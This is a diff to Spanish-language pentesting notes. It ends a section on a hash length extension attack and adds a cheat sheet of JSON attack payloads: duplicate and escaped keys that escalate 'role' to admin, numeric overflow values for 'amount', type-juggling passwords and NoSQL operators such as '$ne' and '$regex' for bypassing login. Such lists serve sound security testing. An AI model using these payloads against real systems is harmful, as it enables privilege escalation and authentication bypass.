@@ -24,3 +24,46 @@ New string: transaction%5fid%3d97a57c06588fd7ab91cea2a500e3177d%26amount%3d15%2e
 ### Request Exitosa (cambiar el & por %26 para evitar errores).
 <img width="1440" height="437" alt="image" src="https://github.com/user-attachments/assets/bc11ee00-55c3-4ba4-b4e7-3fc3d73117c3" />
 https://github.com/iagox86/hash_extender
+⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘
+
+**`⃤⃞⃟⃤`** Vulnerabilidades JSON.
+
+```asm
+{"role": "user", "Role": "admin"}
+{"role": "user"} {"role": "admin"}
+{"role": "user", "\u0072ole": "admin"}
+{"user": {"role": "user", "role": "admin"}}
+{"role": "user", "role\ud800": "admin"}
+{"username": ["admin"], "role": "user"}
+{"role": "user", /* "role": "admin", */ "x": 1}
+{"role":"user","role":["admin"]}
+{"id":1,"id":"2"}
+{"amount": 9007199254740993}
+{"amount": 999999999999999999999999999999999999999999999999999999999999999999999999999999999999999999999999}
+{"amount": 1.0}
+{"amount": 1E2}
+{"amount": -0}
+{"amount": 1e400}
+{"amount": NaN}
+{"amount":2147483648}
+{"amount":9223372036854775808}
+{"amount":1e-400}
+{"amount":0.30000000000000004}
+{"amount":+100}
+{"amount":0100}
+{"password":true}
+{"password":0}
+{"password":null}
+{"password":[]}
+{"password": ""}
+{"password": false}
+{"password": [""]}
+{"password": 1}
+{"password": 1.0}
+{"password": "0"}
+{"password": "0e12345"}
+{"password": {}}
+{"password": {"$ne": null}}
+{"password": {"$gt": ""}}
+{"password": {"$regex": ".*"}}
+```
